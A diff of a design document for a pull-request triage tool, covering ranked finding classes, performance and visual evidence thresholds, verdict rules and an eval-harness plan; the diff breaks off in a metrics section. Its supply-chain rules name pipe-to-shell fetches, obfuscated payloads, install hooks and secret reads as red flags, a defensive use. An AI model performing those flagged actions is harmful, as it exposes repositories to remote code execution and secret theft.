@@ -1,361 +1,217 @@
 # PR Storyboard — Anti-Noise Rubric & Eval Framework
 
-This document defines the triage rules, verdict rubric, and offline evaluation harness for **PR Storyboard**. Its goal is to turn agent-generated pull requests into fast, trustworthy merge decisions without recreating the comment noise of line-by-line review bots.
+Triage rules, verdict rubric, evidence thresholds, and offline evaluation plan for **PR Storyboard**, a native Rust desktop app (Rune framework) that turns agent-generated pull requests into fast merge decisions.
 
-## Grounding in Research Signals
+Each PR storyboard presents four evidence views alongside the original request:
+1. **Interface** — before/after captures with marked regions.
+2. **Performance** — before/after sample series plus summary metrics.
+3. **Behavior timelines** — ordered runtime and agent-action sequences.
+4. **Code notes** — file/line anchors tying claims to the diff.
 
-Every rule in this rubric traces directly to the X signals captured in `README.md` and the prototype data model in `index.html`:
+## Research Signals (`README.md`)
 
-| Signal | Source | Design Constraint in This Rubric |
+| Signal | Source | Constraint in This Rubric |
 | --- | --- | --- |
-| Review bots flood PRs with verbose comments nobody cares about; reviewers care about architectural impact, not class names | `@JorgeCastilloPr` | Hard wall between **decision blockers** and the collapsed **nitpick counter** (`noise[]`). Cosmetic feedback can never flip a PR to `Needs decision`. |
-| Merged PRs and agent traces can serve as evals for review quality and specs | `@BHolmesDev` | Offline replay harness over **20–50 historical merged PRs** (plus prompts, CI runs, bot comments, agent traces, and post-merge outcomes) gating every rubric or prompt change. |
-| ~5,000 fake skills on `skills.sh` spreading malware | `@psoheil` | Any suspicious script, skill, hook, CI workflow, or agent-trace anomaly is a **Rank 0 blocker**—never hidden as routine config churn. |
-| Agents write more code than humans can review; diffs alone don't prove intent | `@Dekrov_Dev`, `@alexlavaee` | Request-vs-result (`asks[]`) is evaluated before code style; subtle intent bugs block even when CI is green. |
-| Demand for draft/branch safety before agents touch production data | `@Klehmann79` | High-risk auth, database, and irreversible changes surface at the top of the verdict with explicit rollback assessment (`undo`). |
+| Review bots flood PRs with line noise; reviewers care about architectural impact, not class names | `@JorgeCastilloPr` | Hard wall between **findings** and the collapsed **nitpick counter** (`hidden_nitpick_count`). Cosmetic feedback never flips a verdict. |
+| Merged PRs and agent traces work as evals for review quality and specs | `@BHolmesDev` | Offline replay over **20–50 historical merged PRs** in plain JSON (`evals/cases/*.json`), executed by a Rust runner before rubric/prompt changes ship. |
+| ~5,000 fake skills on `skills.sh` spreading malware | `@psoheil` | Suspicious scripts, skills, hooks, CI workflows, or agent-trace anomalies are **Rank 0 findings**—never hidden as config churn. |
+| Diffs alone do not prove the code did what was asked | `@Dekrov_Dev`, `@alexlavaee` | Intent (`asks`) is evaluated ahead of style; subtle bugs block even with green CI. |
+| Demand for draft/branch safety before agents mutate production data | `@Klehmann79` | High-risk auth, database, and irreversible changes surface at Rank 0 with rollback impact. |
 
 ---
 
 ## 1. Anti-Noise Triage Rules
 
-Every finding produced by static checks, diff analysis, bot comments, or agent-trace inspection is classified into exactly one of two buckets:
+Every signal from static checks, diff analysis, evidence diffs, bot comments, or agent traces goes into one of two buckets: **Finding** (blocks `Ready`, ranked into the headline) or **Nitpick** (counted and collapsed; never blocks `Ready`).
 
-1. **Decision item (Blocker)** — surfaced in the storyboard frames (`asks`, `risks`, `checks`, `proof`), ranked into the headline verdict, and turned into an actionable fix chip for the agent.
-2. **Nitpick (`noise[]`)** — counted by category and tucked into the collapsed nitpick disclosure (`N nitpicks hidden`). Never affects the verdict.
+### 1.1 Never-Hide Findings (Priority Ranks)
 
-### 1.1 Never-Hide Blockers (Must Surface as Decision Items)
+Lower rank = higher headline priority. Every finding must cite concrete evidence (code note, CI check, interface mark, performance metric, or behavior/trace event); ungrounded speculation is dropped.
 
-The following six classes are **never** allowed into `noise[]`. Ranking aligns with `issues(pr)` in `index.html` (lower rank = higher headline priority):
-
-| Rank | Blocker Class | Storyboard Field | Concrete Trigger Criteria | Prototype Reference |
-| --- | --- | --- | --- | --- |
-| **0** | **Suspicious script / skill / supply-chain change** (`@psoheil`) | `risks[]` (`lvl: "high"`, `z: "Infrastructure"` or `"Agent tooling"`) | Adds or edits agent skills/prompts (`.claude/`, `.cursor/`, `.agents/`, `skills.sh` installs, MCP server configs), package lifecycle scripts (`postinstall`, `preinstall`, `prepare`), git hooks, CI workflow permissions/secrets (`.github/workflows/`), or unrequested external binary/script fetches (`curl \| sh`, obfuscated payloads). Also triggered by agent traces showing unexpected network calls, secret env reads, or writes outside the repo/worktree. | New safety class extending `ZONES` |
-| **0** | **High-risk Auth / DB / Irreversible change** (`@Klehmann79`) | `risks[]` (`lvl: "high"`, `z: "Auth" \| "Database" \| "Infrastructure" \| "API"`) | Breaks or weakens authentication, authorization, session persistence, or tenant isolation; drops/truncates tables or columns or runs destructive backfills without rollback; introduces table-locking migrations on hot tables; breaks public API/webhook contracts; mutates production data irreversibly (`undo` indicates data loss or cannot cleanly revert). | `#317` (logs out all users; drops `sessions` table) |
-| **1** | **Broken intent** (`@Dekrov_Dev`, `@alexlavaee`) | `asks[]` (`s: "missing" \| "partial"`) | Any explicit requirement in the user prompt/issue is unimplemented (`missing`), partially implemented (`partial`), or contradicted by an edge-case bug (e.g., ignored filters, double delivery on timeout, off-by-one boundary, lost state, visual regression against an explicit "keep the same" ask). | `#482` (ignores filters), `#320` (double delivery), `#493` (chart colors changed) |
-| **2** | **Failing or missing required check** | `checks[]` (`s: "fail"`) | Any required CI job, typecheck, unit/integration/E2E test, security scan, or build check fails, errors, or was skipped/disabled by the PR itself. | `#320` (1 of 9 E2E failed) |
-| **3** | **Missing visual evidence** | `proof.missing: true` | Diff modifies user-visible UI, layout, typography, styles, charts, icons, or user-facing copy in rendered pages/components, AND no before/after screenshot, visual diff, or preview capture is attached. Exempt when changes are strictly non-visual (backend-only, pure tests, comments, internal types, or non-rendered data pipelines), in which case `proof.none` applies. | `#491` (rewrote empty projects page with no screenshots) |
-| **4** | **Unrequested scope** | `asks[]` (`s: "extra"`) | Agent added features, endpoints, UI controls, new dependencies, or broad cross-module refactors that were not requested in the prompt/issue and are not strictly required to fulfill it. | `#482` (added unrequested PDF export) |
-
-> **Grounding requirement:** Every surfaced blocker must point to concrete evidence—either a file/line (`f`), a CI check name, a missing-proof rule match, or an agent-trace event. Ungrounded speculation ("this might be slow someday") is dropped or demoted, never surfaced as a blocker.
-
-### 1.2 Hidden Nitpick Counter (`noise[]`)
-
-Findings that do not change correctness, user intent, security, reversibility, or check status are folded into `noise[]` as `[kind, count, example]`:
-
-| `noise[]` Kind | What Belongs Here | Concrete Examples |
+| Rank | Class | Trigger Criteria |
 | --- | --- | --- |
-| `Naming` | Local variable, private helper, or internal component naming preferences | `Consider renaming "rows" to "invoiceRows"`; `"w" is too short`; `Component name could be more specific` |
-| `Formatting` | Whitespace, trailing commas, line length, quote style, SQL casing, import sorting | `Prefer trailing commas`; `Line exceeds 100 characters`; `Sort imports alphabetically`; `SQL keywords should be uppercase` |
-| `Style` | Non-behavioral language idioms when lint/CI already passes | `Prefer early return over else`; `Prefer rem over px`; `Extract magic number 5 into a constant` |
-| `Docs` | Optional comments, JSDoc on internal functions, README mentions for small changes | `Add a JSDoc comment to toCsv()`; `README does not mention this module` |
-| `Minor refactor` | Micro-optimizations or small local DRY suggestions that do not fix a bug or reduce blast radius | `Inline one-line helper`; `Combine two adjacent map calls on a 10-item array` |
+| **0** | **Suspicious script / skill / supply-chain** (`@psoheil`) | Adds or edits agent skills/prompts (`.claude/`, `.cursor/`, `.agents/`, `skills.sh`, MCP configs), package lifecycle scripts (`postinstall`, `preinstall`, `prepare`), git hooks, CI workflow secrets/permissions (`.github/workflows/`), or remote pipe-to-shell fetches; or agent trace shows unexpected outbound hosts, secret reads, or writes outside the repo. |
+| **0** | **High-risk Auth / DB / Irreversible** (`@Klehmann79`) | Breaks auth/authorization/tenant isolation or invalidates active sessions; drops/truncates tables or columns or runs destructive/table-locking migrations without rollback; breaks public API contracts; causes irreversible production data loss. |
+| **1** | **Broken intent & invalid/regressed behavior** | Any prompt requirement is `missing` or `partial`; edge-case bug contradicts intent (even with green CI); performance regresses past thresholds or breaks an explicit performance ask (Section 2); visual output contradicts the prompt (Section 3). |
+| **2** | **Failing or bypassed required check** | Any required CI job, typecheck, test suite, security scan, or build check fails, errors, or was disabled by the PR. |
+| **3** | **Missing visual evidence** | Diff modifies user-visible UI without an attached before/after interface capture (Section 3). |
+| **4** | **Unrequested scope** | Agent added unasked features, endpoints, visible UI controls, dependencies, or unrelated cross-module refactors. |
 
-**Hard anti-noise rules (`@JorgeCastilloPr`):**
-- Raw line comments from third-party review bots (CodeRabbit, Copilot Review, Danger, etc.) are **ingested as candidates**, never shown verbatim in the decision view.
-- A PR with 0 blockers and 30 nitpicks is still **`Ready`**.
-- Duplicate nitpicks of the same kind are aggregated into one row per `kind` with a single representative example, matching `index.html`.
+### 1.2 Hidden Nitpick Counter
 
-### 1.3 Boundary & Escalation Rules (Gray-Zone Tie-Breakers)
+Non-behavioral suggestions are collapsed by category (`Naming`, `Formatting`, `Style`, `Docs`, `Minor refactor`) into a single count with one example per category:
+- Third-party review bot comments are ingested as candidates, never surfaced verbatim.
+- Any nitpick count (`0` to `∞`) still yields `Ready` when there are zero findings.
 
-When a finding sits near the line between nitpick and blocker, apply these deterministic tie-breakers:
+### 1.3 Gray-Zone Tie-Breakers
 
-| Looks Like a Nitpick | Actually a Blocker When... | Target Class |
+| Looks Like a Nitpick | Escalates to a Finding When... | Rank |
 | --- | --- | --- |
-| `Naming` | Renames a public API field, URL route, GraphQL field, DB column, env var, CLI flag, or serialized payload key without backwards compatibility | High-risk `API` / `Database` (Rank 0) or Broken intent (Rank 1) |
-| `Formatting` / `Style` | Breaks the repo's required CI lint/format gate | Failing check (Rank 2) |
-| `Formatting` / Config edit | Modifies `.github/workflows/*`, `package.json` scripts, linter/test ignore lists to silence failures, or agent skill/MCP files | Suspicious script/skill (Rank 0) or Failing check (Rank 2) |
-| `Docs` | User prompt explicitly asked to update docs/migration notes and it was omitted, OR public API docs contradict the new behavior | Broken intent (Rank 1) |
-| `Minor refactor` | Touches unrelated files/modules outside the requested scope, or alters runtime behavior/error handling | Unrequested scope (Rank 4) or Broken intent (Rank 1) |
-| `Visual polish` (e.g., color/spacing) | User prompt explicitly required visual parity ("charts should look the same", "fits on 320px") and the change violates it | Broken intent (Rank 1, like `#493`) |
-| `Dependency bump` | Adds an unrequested package, switches to an unverified registry/git URL, or introduces lifecycle install scripts | Unrequested scope (Rank 4) or Suspicious script/skill (Rank 0) |
+| `Naming` | Renames a public API field, route, GraphQL field, DB column, env var, CLI flag, or serialized key without compatibility | 0 or 1 |
+| `Formatting` / `Style` | Breaks a required CI lint/format gate | 2 |
+| Config / script edit | Modifies CI workflows, install hooks, test ignore lists to silence failures, or agent skill/MCP files | 0 or 2 |
+| `Docs` | Prompt explicitly asked for doc/migration updates and they were omitted | 1 |
+| `Minor refactor` | Touches unrelated modules outside requested scope or changes runtime behavior | 4 or 1 |
+| `Dependency bump` | Adds an unrequested package, unverified registry/git URL, or install lifecycle script | 4 or 0 |
 
-### 1.4 Risk Severity Calibration (`low` / `medium` / `high`)
+### 1.4 Risk Severity (`low` / `medium` / `high`)
 
-Aligned with `ZONES` in `index.html` (`User-facing`, `API`, `Auth`, `Database`, `Infrastructure`, plus `Agent tooling / Supply chain` tracked either under `Infrastructure` or as a 6th zone):
-
-- **`low`**: Scoped, easily reversible (`Safe to revert`), no schema/auth/contract break (e.g., CSS fix under 480px `#488`, non-locking DB index `#322`, nullable column `#320`, read-only endpoint `#482`). Shown in "What it touches", **does not block `Ready`**.
-- **`medium`**: Noticeable blast radius but bounded and reversible (e.g., new UI entry point for a role `#482`, increased outbound webhook traffic `#320`, new required runtime dependency with fallback plan `#317`, chart library upgrade `#493`). Highlighted amber in the strip and "What it touches", **does not block `Ready` on its own** unless repo policy escalates that zone.
-- **`high`**: Security/auth regression, destructive or locking DB change, irreversible data mutation, production outage/lockout path, breaking public contract, or suspicious script/skill/supply-chain change. **Always a Rank 0 blocker** (`Needs decision`).
+Evaluated across `User-facing`, `API`, `Auth`, `Database`, `Infrastructure`, and `Agent tooling`:
+- **`low`**: Scoped, cleanly reversible, no contract/auth/data break. Shown, does not block `Ready`.
+- **`medium`**: Bounded, reversible blast radius (e.g., new role-gated UI entry point, higher outbound traffic). Highlighted, does not block `Ready` unless repo policy escalates that zone.
+- **`high`**: Security/auth regression, destructive/locking DB change, irreversible data mutation, outage/lockout path, breaking contract, or suspicious script/skill change. Always a **Rank 0 finding**.
 
 ---
 
-## 2. Verdict Rubric (`Ready` vs `Needs decision`)
+## 2. Performance Evidence Rules
 
-### 2.1 Exact Decision Predicate
+> **Calibration notice:** Every numerical threshold in this section is a **starting value to calibrate** against the replay corpus—not a measured universal fact. Repos may override budgets and floors in config.
 
-Mirrors `issues(pr)` and `status(pr)` in `index.html`, extended with explicit safety and uncertainty checks:
+Performance before/after evidence (sample series + summary metrics) is **always shown** in the storyboard when measured. A worse number becomes a **finding** only when it triggers one of the rules below; otherwise it is **shown only** and does not block `Ready`.
 
-A PR receives verdict **`Ready`** **if and only if ALL** of the following hold:
+### 2.1 Noise Between Runs (Jitter Gate)
+- Require repeated runs (starting value to calibrate: `>= 5` runs per side) and compare `|after - before|` against baseline run-to-run jitter (`stddev` or `MAD`).
+- **Rule:** If `|after - before| <= 2.5 × baseline_jitter` *(starting value to calibrate)*, treat the change as measurement noise -> **show only**, never a finding.
 
-1. **Intent complete:** Every requested item in `asks[]` (where `a !== null`) has `s === "done"`.
-2. **Scope clean:** Zero items in `asks[]` have `s === "extra"`.
-3. **No high risk:** Zero items in `risks[]` have `lvl === "high"` (including Auth, Database, Irreversible, and Suspicious script/skill triggers).
-4. **Checks green:** All required checks in `checks[]` have `s === "pass"` (none `fail`, `error`, or `pending`).
-5. **Proof present:** If the PR modifies user-visible UI, visual proof (`proof.shots` or verified visual diff) is attached (`proof.missing !== true`). If the prompt asked for a measurable improvement (e.g., latency/query count), before/after metrics (`proof.before`/`proof.after`) are present or verified by test output.
-6. **Sufficient context:** The original request (prompt, issue, or PR spec) and full diff were available to evaluate intent.
+### 2.2 Minimum Relative AND Absolute Change (Dual Gate)
+To avoid noisy alerts on tiny baselines (e.g., `18 ms -> 20 ms`), a regression outside jitter becomes a finding only if it exceeds **both** a relative threshold **and** an absolute floor *(all starting values to calibrate)*:
 
-Otherwise, the PR receives verdict **`Needs decision`**.
+| Metric | Relative Threshold | Absolute Floor | Below Either (No Target Crossed) |
+| --- | --- | --- | --- |
+| Latency (`p50` / `p95` / `p99`) | `>= +15%` | `>= +10 ms` | Show only |
+| Throughput (`req/s` / ops) | `<= -10%` | `>= 25 req/s` drop | Show only |
+| Peak memory (`RSS` / heap) | `>= +15%` | `>= +16 MB` | Show only |
+| Queries / round-trips per request | `>= +20%` | `>= +2` queries (or any new N+1 loop) | Show only |
 
-| Criterion | `Ready` | `Needs decision` |
+### 2.3 Crossed Target (SLO / Budget)
+- If a metric has a configured target/budget and crosses it (`before <= target` and `after > target`), or worsens an already-breached target beyond jitter (2.1), emit a **finding** even if the delta is below the relative percentage in 2.2 *(e.g., `94 ms -> 105 ms` against a `100 ms` target)*.
+- Severity: **Rank 1** by default; **Rank 0** if the breach causes an outage/timeout risk on a critical path.
+
+### 2.4 Trade-Offs (e.g., Reads 9x Faster, Writes 12% Slower)
+- Evaluate **every** measured metric independently; a headline win never masks or averages away a regression on another path.
+- When one metric improves sharply while another regresses:
+  - **Show only** if the regression stays within jitter (2.1) OR below the dual gate (2.2) without crossing a target (2.3)—for example, reads `9x` faster while writes move `40 ms -> 44.8 ms` (`+12%`, `+4.8 ms`, target `100 ms`).
+  - **Finding (Rank 1)** if the secondary regression exceeds **both** 2.1 and 2.2, OR crosses a target (2.3), OR violates an explicit prompt constraint (e.g., *"without slowing down writes"*), unless the prompt explicitly authorized that trade-off and no hard target is breached.
+
+### 2.5 Bundle & Binary Size
+Measured on compressed web assets (gzip/brotli) or stripped native release binaries *(starting values to calibrate)*:
+- **Web bundle:** Finding when growth is `>= +5%` **AND** `>= +15 KB` (compressed), **or** crosses a bundle budget.
+- **Native binary:** Finding when growth is `>= +5%` **AND** `>= +250 KB` (stripped), **or** crosses a binary size budget.
+- Smaller deltas (e.g., `+6 KB` / `+0.04%` from audit logging) are **show only**.
+- Unexplained size growth from an unrequested dependency also triggers Rank 4 (`unrequested_scope`), or Rank 0 if paired with suspicious scripts.
+
+### 2.6 Invalid Improvement ("Faster Because Something Broke")
+A faster or smaller metric is **never** accepted as positive proof in isolation. Escalate to a **Rank 0 or Rank 1 finding** when a metric improves alongside a broken invariant, such as:
+- Session check latency drops near `0 ms` because existing sessions were wiped/invalidated or auth middleware was skipped.
+- Endpoint p95 drops because error rate rose (fast `401`/`500`) or responses returned empty/truncated payloads.
+- Query count or bundle size drops because required data or UI features were dropped.
+
+Every performance win must be cross-checked against error rates, output/behavior timelines, and auth checks.
+
+---
+
+## 3. Interface Evidence Rules
+
+Interface evidence shows before/after captures with **marked regions** so reviewers can verify visual changes without hunting pixel diffs.
+
+### 3.1 Minimum Useful Content of a Mark
+Every mark rendered on a capture must contain:
+1. **`region`:** normalized bounding box (`{ x, y, w, h }` in `0.0–1.0` viewport coordinates) tightly framing the affected element or group—never a full-screen box unless the entire layout shifted.
+2. **`label`:** short plain-language label (≤ 10 words) naming what changed or broke (e.g., `"Unrequested PDF button"`, `"Chart colors changed to library defaults"`).
+
+A region without a label, or a generic label like `"Visual diff"`, is invalid and cannot back a finding.
+
+### 3.2 When a Visual Difference Becomes a Finding
+- **Missing capture (`Rank 3`):** Diff touches rendered UI (components, templates, styles, icons, charts, user-facing copy) and no before/after capture is attached.
+- **Broken visual intent (`Rank 1`):** Capture shows overflow, clipping, overlap, missing requested element, or unintended style/theme drift contradicting the prompt (e.g., colors changed when asked to keep appearance identical).
+- **Unrequested visible element (`Rank 4`):** Capture introduces a visible button, banner, badge, modal, or layout shift outside what was requested.
+
+### 3.3 Expected Visual Changes That Must Stay Quiet
+- **Requested changes:** Visual updates that directly match the prompt are shown in before/after with `kind: "expected"` marks for quick orientation, producing **zero findings**.
+- **Render noise:** Subpixel anti-aliasing, OS font-hinting variance, dynamic timestamps/avatars, or pixel diffs below the visual noise floor *(starting value to calibrate: `< 0.1%` changed pixels in unaffected regions with layout box shift `<= 2 px`)* must stay quiet.
+- **Non-visual UI changes:** Pure keyboard/focus/ARIA/state changes that do not alter rendered layout do not require screenshots (`interface.status: "not_applicable"`) when verified by behavior timelines or tests.
+
+---
+
+## 4. Verdict Rubric (`Ready` vs `Needs decision`)
+
+### 4.1 Deterministic Decision Rule
+A PR is **`Ready`** (`"ready"`) **if and only if ALL** hold:
+1. Every requested ask is `done` and `0` unrequested `extra` asks exist.
+2. Zero `high` risks (Auth, DB, Irreversible, or Suspicious script/skill).
+3. All required checks pass (`0` failed, errored, pending, or bypassed).
+4. Performance evidence has `0` findings under Section 2 (show-only deltas allowed).
+5. Interface evidence has `0` findings under Section 3 (missing capture only blocks UI-changing PRs).
+6. Original request and diff were available to evaluate.
+
+Otherwise the verdict is **`Needs decision`** (`"needs_decision"`).
+
+### 4.2 Fail-Closed Uncertainty Rule
+A false `Ready` risks merging broken or malicious agent code in one keystroke; a false `Needs decision` costs ~15 seconds of glance time. Therefore:
+- Missing prompt/spec, pending required checks, unreadable/truncated diffs, or missing agent traces on skill/hook PRs **fail closed** to `Needs decision`.
+
+### 4.3 Headline & Root-Cause Deduplication
+- Headline = `summary` of the first finding in priority order (`Rank 0 -> Rank 4`; ties break Security/Skill -> Auth -> Irreversible DB -> API -> Intent/Perf -> Check -> Proof -> Scope).
+- **One root cause = one finding:** Multiple symptoms from a single defect (e.g., missing auth check on 5 routes, or a single write trigger violating both a latency budget and the prompt) collapse into one finding listing all anchors.
+- Workflow states (`agent_working`, `paused`, `merged`) are orthogonal to the review verdict.
+
+---
+
+## 5. Eval Harness Plan (20–50 Past Merged PRs)
+
+### 5.1 Corpus & Stratification
+Start with **30** historical PRs and expand to **50** (up to 15% red-team fixtures for rare skill/supply-chain attacks). Target mix for 40 PRs:
+- **35% Clean + nitpick-heavy (`Ready`)** — includes small show-only performance slowdowns and expected visual updates.
+- **25% Subtle bugs & hidden performance regressions (`Needs decision`)** — especially PRs reverted or hotfixed within 14 days despite green CI.
+- **15% High-risk Auth / DB / Irreversible / Scope creep (`Needs decision`)**.
+- **12.5% Visual PRs (`Ready` / `Needs decision` split)** — verifies missing-capture detection and quiet expected diffs.
+- **12.5% Suspicious script / skill / trace cases (`Needs decision`)** — 0% false-`Ready` tolerance.
+
+### 5.2 Ground-Truth & Anti-Leakage Protocol
+1. Snapshot the PR at the **pre-fix review commit** (before human review comments or follow-up fixups).
+2. Capture prompt/issue, diff summary/files, CI checks, evidence (interface marks, performance series+metrics, behavior timelines, code notes), raw bot comments, and agent trace.
+3. Strip human comments, approvals, and merge/revert history from model inputs.
+4. Label ground truth from post-merge outcomes (14-day revert/hotfix -> `needs_decision`) plus two independent engineers adjudicating `expected.verdict`, ordered `expected.finding_ids`, and `expected.hidden_nitpick_count`.
+
+### 5.3 Fixture Format & Rust Runner
+- Fixtures live as plain JSON in `evals/cases/eval-*.json` (zero Node/Python tooling).
+- A Rust eval runner (`serde` deserialization) loads `evals/cases/*.json`, executes deterministic evidence/safety rules plus the storyboard analyzer, and grades:
+  - Exact verdict match (`expected.verdict`),
+  - Exact ordered finding list (`expected.finding_ids`) with valid diff/metric/region anchors,
+  - Nitpick suppression (`expected.hidden_nitpick_count`, zero nitpicks promoted),
+  - Show-only metrics staying non-blocking (`expected.shown_only_metrics`),
+  - Repeatability across `N = 3` runs for any LLM stage.
+
+### 5.4 Scoring Metrics & Release Gates
+
+Positive = `needs_decision`, Negative = `ready`.
+
+| Metric | Target (v1) | Release Gate (Hard Fail) |
 | --- | --- | --- |
-| `asks[]` (requested items) | 100% `done` | Any `missing` or `partial` |
-| `asks[]` (unrequested items) | 0 `extra` | >= 1 `extra` |
-| `risks[]` (incl. script/skill safety) | Max `low` or `medium` | Any `high` |
-| `checks[]` (required) | 100% `pass` | Any `fail`, `error`, `pending`, or bypassed |
-| `proof` | `shots`, `before/after`, or valid `none` | `missing: true` on visual/metric change |
-| `noise[]` (nitpicks) | Any count (`0` to `∞`) | Never causes `Needs decision` |
+| **Rank-0 False-`Ready` Rate** (`FN_rank0 / Total_rank0`) | `0%` | `> 0%` |
+| **Overall False-`Ready` Rate** (`FN / (TP + FN)`) | `<= 5%` | `> 5%` |
+| **`Needs decision` Recall** (`TP / (TP + FN)`) | `>= 95%` | `< 92%` |
+| **`Needs decision` Precision** (`TP / (TP + FP)`) | `>= 88%` | `< 82%` |
+| **Pure-Nitpick `Ready` Accuracy** | `>= 95%` | `< 90%` |
+| **Noise Leakage Rate** (`nitpicks in findings / total findings`) | `<= 3%` | `> 5%` |
+| **Root-Cause Finding Recall (anchored)** | `>= 90%` | `< 85%` |
+| **Verdict Stability (3 runs)** | `>= 97%` | `< 95%` |
 
-### 2.2 Fail-Closed Uncertainty Rule
-
-A false **`Ready`** is far more expensive than a false **`Needs decision`**: a false `Ready` encourages one-keystroke merging (`a`) of broken or unsafe agent code, whereas a false `Needs decision` costs ~15 seconds of human glance.
-
-Therefore, the verdict engine must **fail closed**:
-- **Missing request/spec:** If neither prompt, linked issue, nor meaningful PR description exists, emit a Rank 1 issue (`"No original request found to verify against"`) -> `Needs decision`.
-- **Checks still running or unavailable:** Required checks in `pending` or missing CI status -> `Needs decision` (or stay in `Agent working` if the agent just pushed).
-- **Truncated/binary/unreadable diff or missing agent trace on a skill/config PR:** Flag as high-risk / unverifiable -> `Needs decision`.
-
-### 2.3 Headline Selection & Deduplication
-
-- **Headline (`verdict`):** Always the `head` of the single highest-priority open issue (lowest `rank`, ties broken by severity order: Suspicious script/skill -> Auth/Security -> Irreversible DB -> Broken API -> Missing ask -> Partial ask -> Failing check -> Missing proof -> Extra scope).
-- **Secondary summary (`also`):** Concise semicolon-separated summary of remaining open issues (`issues.slice(1)`), capped to top 3 distinct root causes with `"+N more"` if longer.
-- **Root-cause deduplication:** If one mistake causes 5 line-level findings (e.g., missing auth middleware on 5 sub-routes), emit **one** blocker item listing the affected files, not 5 separate chips.
-- **Zero-issue headline:** `"It does what you asked"`.
-
-### 2.4 Orthogonal Workflow States
-
-As in `index.html`, workflow states (`agent` working, `paused`, `merged`) control inbox grouping and action buttons, while the rubric above governs the underlying review verdict (`Ready` vs `Needs decision`) once a revision is ready for human review.
+### 5.5 Continuous Regression Ratchet
+Every production false-`Ready` (later reverted/hotfixed) and every reviewer-dismissed false blocker becomes a permanent JSON fixture in `evals/cases/`. Fixtures are never deleted to make a prompt change pass.
 
 ---
 
-## 3. Eval Harness Plan (20–50 Past Merged PRs)
+## 6. Eval Fixtures (`evals/cases/*.json`)
 
-Grounded in `@BHolmesDev`'s insight—using past merged PRs and agent traces as evals—we validate the triage rules and verdict engine offline before shipping any prompt, heuristic, or model update.
+All 7 starter fixtures live in `evals/cases/` and cover every rule class above:
 
-### 3.1 Corpus Design (20–50 Curated PRs)
-
-Start with **30 PRs** (v1 baseline) and expand to **50 PRs** (release gate), drawn from real historical merged PRs (plus up to 15% synthetic/red-team fixtures for rare supply-chain attacks where historical examples are scarce).
-
-**Target stratification (for a 40-PR suite):**
-
-| Bucket | Count | Share | Expected Verdict | Purpose |
-| --- | --- | --- | --- | --- |
-| **Clean + nitpick-heavy PRs** | 14 | 35% | `Ready` | Calibrate anti-noise filter (`@JorgeCastilloPr`); ensure high-volume bot nitpicks do not cause false positives |
-| **Subtle bugs / broken intent** (incl. PRs later reverted or hotfixed within 14 days) | 10 | 25% | `Needs decision` | Measure recall on hard semantic bugs where CI passed |
-| **High-risk Auth / DB / Irreversible / Unrequested scope** | 6 | 15% | `Needs decision` | Verify Rank 0 risk detection and Rank 4 scope creep detection |
-| **Visual PRs (half with screenshots, half without)** | 5 | 12.5% | Split (`Ready` / `Needs decision`) | Verify visual-change classifier avoids flagging backend PRs while catching missing UI screenshots |
-| **Suspicious script / skill / CI / agent-trace cases** (`@psoheil`) | 5 | 12.5% | `Needs decision` | Red-team supply-chain and agent-tooling safety (0% false-`Ready` tolerance) |
-
-### 3.2 Ground-Truth Labeling & Anti-Leakage Protocol
-
-1. **Snapshot the pre-fix revision:** Capture the PR **at the commit where review happened** (not the final squashed merge commit after human reviewers already caught the bug).
-2. **Collect full context per fixture:**
-   - Original task prompt / linked issue / PR description (`request`)
-   - Unified git diff + changed file list (`diff`)
-   - CI check results at that revision (`checks`)
-   - Attached media / PR body images / benchmark output (`attachments`)
-   - Raw line comments from existing review bots (`raw_bot_comments`)
-   - Agent execution trace, if available (`agent_trace`: commands run, skills loaded, files touched, outbound hosts)
-3. **Strip leakage:** Remove human review comments, approval state, merge commits, and follow-up hotfix links from the model input.
-4. **Assign ground truth using outcome + dual review:**
-   - Outcome signal: PRs reverted or patched by a bugfix within 14 days default to `Needs decision` (with the actual bug recorded in `must_surface`).
-   - Two engineers independently label `expected_verdict`, `must_surface` blockers (with file/line anchors), and `expected_noise` categories; disagreements are adjudicated into explicit tie-breaker updates in Section 1.3.
-
-### 3.3 Fixture Schema (`evals/cases/<id>.json`)
-
-Each replay case is stored as a self-contained JSON fixture compatible with `index.html`'s storyboard output shape:
-
-```json
-{
-  "id": "eval-001",
-  "source": "merged-pr | reverted-pr | red-team",
-  "repo": "harbor-api",
-  "agent": "Claude Code",
-  "input": {
-    "title": "Switch invoice list to cursor pagination",
-    "prompt": "Replace offset pagination on GET /api/invoices with cursor pagination so pages never skip or duplicate invoices.",
-    "diff_ref": "evals/diffs/eval-001.patch",
-    "checks": [
-      { "n": "CI", "d": "passed", "s": "pass" },
-      { "n": "E2E", "d": "31 of 31", "s": "pass" }
-    ],
-    "attachments": [],
-    "raw_bot_comments": [
-      { "file": "src/invoices/list.ts", "line": 14, "body": "Consider renaming `cur` to `cursorTimestamp`." }
-    ],
-    "agent_trace": {
-      "skills_loaded": [],
-      "commands": ["npm test"],
-      "files_written": ["src/invoices/list.ts", "test/invoices.test.ts"],
-      "outbound_hosts": []
-    }
-  },
-  "expected": {
-    "verdict": "decision",
-    "top_rank": 1,
-    "must_surface": [
-      {
-        "field": "asks",
-        "status": "partial",
-        "file_match": "src/invoices/list.ts",
-        "concept": "cursor without id tie-breaker skips invoices sharing identical created_at"
-      }
-    ],
-    "forbidden_blockers": ["Naming", "Formatting", "Style", "Docs"],
-    "min_noise_hidden": 5,
-    "max_open_issues": 2
-  }
-}
-```
-
-### 3.4 Replay Harness Execution & CI Gate
-
-Planned runner: `evals/run` (local CLI + CI job on every change to rubric, prompts, heuristics, or model version).
-
-1. **Load** all fixtures from `evals/cases/*.json` and their patch files.
-2. **Run** the deterministic pre-filters (CI status, visual file matcher, skill/script/workflow diff scanner, agent-trace policy checker) + LLM storyboard generator to emit a storyboard JSON matching `index.html`'s PR object (`asks`, `risks`, `undo`, `checks`, `proof`, `noise`).
-3. **Evaluate** each output with two graders:
-   - **Deterministic structural grader:** checks verdict equality, `top_rank`, `proof.missing`, `noise[]` count, valid file paths present in the diff (anti-hallucination), and zero forbidden nitpick blockers.
-   - **Semantic matcher (LLM-as-judge with fixed rubric, audited on 10% sample by humans):** verifies each `must_surface[].concept` is actually explained in the surfaced blocker text—not just a generic warning on the right file.
-4. **Repeatability check:** Run `N = 3` trials per fixture at temperature `0` (or low sampling) to flag flaky verdict flips.
-5. **Report & Gate:** Output a scorecard comparing candidate vs `main` baseline (confusion matrix, per-bucket recall, noise leakage, and per-case diff). Block merge if any release gate regresses.
-
-### 3.5 Scoring Metrics & Release Gates
-
-Let Positive = **`Needs decision`**, Negative = **`Ready`**.
-
